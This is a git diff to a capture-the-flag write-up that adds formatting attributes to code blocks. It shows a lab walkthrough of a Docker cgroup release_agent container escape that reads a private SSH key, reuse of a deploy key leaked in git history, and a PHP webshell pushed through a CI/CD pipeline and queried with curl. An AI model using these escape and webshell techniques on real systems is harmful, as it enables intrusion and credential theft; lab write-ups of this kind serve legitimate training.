@@ -48,6 +48,7 @@ Your answer: maintainers
 Checking......
 Your answer is correct!
 ```
+{: data-commands="1,7,9" }
 
 <h2 id="22-find-the-next-objective">2.2 Find the Next Objective</h2>
 
@@ -75,6 +76,7 @@ User samways may run the following commands on grinchum-land:
     (ALL) NOPASSWD: ALL
 
 ```
+{: data-commands="1,3,5" }
 
 Running `pwd` to see the home directory we landed in, as the user `samaways`.  We run `id` to determine the level of permissions we have, which seems to be a general user.  However, after running `sudo -l` to list our super user rights, it appears as if we can run any `sudo` command without needing to enter a password. JACKPOT! Or should I say.... ITS A CHRISTMAS MIRACLE!
 
@@ -87,6 +89,7 @@ grinchum-land:~$ sudo su
 grinchum-land:/home/samways# id
 uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)
 ```
+{: data-label="Terminal transcript" }
 
 For the next steps, it helps to follow the infamous [hacktricks](https://book.hacktricks.xyz/linux-hardening/privilege-escalation/docker-breakout/docker-breakout-privilege-escalation/docker-release_agent-cgroups-escape), along with a few tweaks:
 
@@ -95,6 +98,7 @@ First, follow the instructions listed on the website to change `rdma` to memory.
 ```text
 grinchum-land:/home/samways# mkdir /tmp/cgrp && mount -t cgroup -o memory cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
 ```
+{: data-label="Terminal transcript" }
 
 ```text
 grinchum-land:/home/samways# ls /tmp/cgrp/
@@ -102,12 +106,14 @@ cgroup.clone_children  cgroup.procs  cgroup.sane_behavior  notify_on_release  re
 grinchum-land:/home/samways# ls /tmp/cgrp/x
 cgroup.clone_children  cgroup.procs  notify_on_release  rdma.current  rdma.max  tasks
 ```
+{: data-label="Terminal transcript" }
 
 Enable `cgroup` notifications on release of the "x" cgroup, by writing a `1` to its `notify_on_release` file.
 
 ```bash
 grinchum-land:/home/samways# echo 1 > /tmp/cgrp/x/notify_on_release
 ```
+{: data-label="Terminal transcript" }
 
 Set RDMA cgroup release agent to execute a `/cmd` script, which will be created later in the script. Note the path to the `/cmd` script, which we are going to create on the host.
 
@@ -118,6 +124,7 @@ grinchum-land:/home/samways# echo "$host_path/cmd" > /tmp/cgrp/release_agent
 grinchum-land:/home/samways# cat /tmp/cgrp/release_agent 
 /var/lib/docker/overlay2/4938ae3f38e39c4c193979d3c0d44c1c1997b533c99db2d769df824b27237bad/diff/cmd
 ```
+{: data-label="Terminal transcript" }
 
 So this is where we have another *slight* deviation from hacktricks, and try to complete the actual objective, which is to read the file `/home/jailer/.ssh/jail.key.priv`
 
@@ -129,6 +136,7 @@ grinchum-land:/home/samways# cat /cmd
 ##!/bin/sh
 cat /home/jailer/.ssh/jail.key.priv > /var/lib/docker/overlay2/4938ae3f38e39c4c193979d3c0d44c1c1997b533c99db2d769df824b27237bad/diff/output
 ```
+{: data-label="Terminal transcript" }
 
 Which then:
 
@@ -183,6 +191,7 @@ grinchum-land:/home/samways# cat /output
                      |   - _ |
                      | -_  -_|
 ````
+{: data-label="Terminal transcript" }
 
 ### Answer {#answer-1}
 
@@ -232,6 +241,7 @@ Receiving objects: 100% (10195/10195), 36.49 MiB | 17.36 MiB/s, done.
 Resolving deltas: 100% (1799/1799), done.
 Updating files: 100% (9320/9320), done.
 ```
+{: data-commands="1,4" }
 
 View the files, just to understand what the current state is, and what might change:
 
@@ -263,6 +273,7 @@ drwxr-xr-x 26 samways users 12288 Dec  9 20:12 wp-includes
 -rw-r--r--  1 samways users  4817 Dec  9 20:12 wp-trackback.php
 -rw-r--r--  1 samways users  3236 Dec  9 20:12 xmlrpc.php
 ```
+{: data-commands="1" }
 
 Look at the Git history:
 
@@ -277,6 +288,7 @@ e19f653 whoops
 abdea0e added assets
 a7d8f4d init commit
 ```
+{: data-commands="1" }
 
 The commit (`e19f653`) that says `whoops` is seems interesting, sounds like someone was making a commit to undo a mistake.  Therefore we want to checkout the commit just *before* that one, `abdea0e`.
 
@@ -286,6 +298,7 @@ Note: switching to 'abdea0e'.
 
 <--Truncated for Brevity -->
 ```
+{: data-commands="1" }
 
 #### Find the SSH Key {#find-the-ssh-key}
 
@@ -302,6 +315,7 @@ drwxr-xr-x 2 samways users  4096 Dec  9 20:22 .ssh
 -rw-r--r-- 1 samways users  7401 Dec  9 20:12 readme.html
 drwxr-xr-x 6 samways users  4096 Dec  9 20:12 wp-content
 ```
+{: data-commands="1" }
 
 Looking inside, it appears to be an SSH key pair:
 
@@ -317,6 +331,7 @@ grinchum-land:~/wordpress.flag.net.internal/.ssh$ cat .deploy.pub
 ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIP7AsdI7HOvk4piOcwLZfDotPqBj2tDq9NBdTUkbZBri sporx@kringlecon.com
 grinchum-land:~/wordpress.flag.net.internal/.ssh$ 
 ```
+{: data-commands="1,2,8" }
 
 #### Prep for Targeting CI/CD {#prep-for-targeting-cicd}
 
@@ -328,6 +343,7 @@ grinchum-land:~$ mkdir .ssh
 grinchum-land:~$ cp ~/wordpress.flag.net.internal/.ssh/.deploy .ssh/
 grinchum-land:~$ chmod 600 .ssh/.deploy 
 ```
+{: data-commands="1,2,3,4" }
 
 The contents of `~/.ssh/config`:
 
@@ -337,6 +353,7 @@ Host gitlab
     IdentityFile ~/.ssh/.deploy
     IdentitiesOnly yes # see NOTES below
 ```
+{: data-label="SSH configuration" }
 
 You can test your configuration:
 
@@ -349,6 +366,7 @@ Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
 Warning: Permanently added 'gitlab.flag.net.internal' (ED25519) to the list of known hosts.
 Welcome to GitLab, @knee-oh!
 ```
+{: data-commands="1" }
 
 So, for a quick recap **1)** the theme of the challenge is CI/CD, and **2)** we've found additional credentials for a repository that was publicly accessible.
 
@@ -366,6 +384,7 @@ grinchum-land:~$ curl http://wordpress.flag.net.internal/zentester
 </head><body>
 <h1>Not Found</h1>
 ```
+{: data-commands="1" }
 
 #### Clone the Repo with Credentials {#clone-the-repo-with-credentials}
 
@@ -376,22 +395,25 @@ Run the command to clone the repository, this time using SSH credentials:
 ```bash
 git clone git@gitlab:rings-of-powder/wordpress.flag.net.internal.git
 ```
+{: data-commands="1" }
 
 Note, in order to push commits, we will also have to configure `user.name` and `user.email` on our local git with the following commands. We can use a bogus username and email:
 
-```text
+```bash
 git config --global user.name "zentester"
 git config --global user.email "zentester@zentesty.com"
 ```
+{: data-commands="1,2" }
 
 From here we can test uploading different shells - by creating the file, `git add` , `git commit`, and `git push`. It took a few attempts, with many shells that didn't work on first try.
 
-```text
+```bash
 echo "<? system($_REQUEST['cmd']); ?>" > zentester.php
 git add .
 git commit -m "bout to get pwned"
 git push
 ```
+{: data-commands="1,2,3,4" }
 
 Shortly after, we are able to navigate to the page, and this time without a `404` error, indicating our webshell worked!
 
@@ -399,6 +421,7 @@ Shortly after, we are able to navigate to the page, and this time without a `404
 grinchum-land:~$ curl http://wordpress.flag.net.internal/zentester.php
 grinchum-land:~$ 
 ```
+{: data-commands="1" }
 
 We enumerate the system and our permissions to find we are the `www-data` user, and find the `flag.txt` in the root directory!
 
@@ -457,6 +480,7 @@ grinchum-land:~$ curl http://wordpress.flag.net.internal/zentester.php?cmd=cat+/
                                 ████████▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓████████                              
                                 ░░░░░░░░▓▓██████████████████░░░░░░░░   
 ```
+{: data-commands="1" }
 
 ### Answer {#answer-2}
 
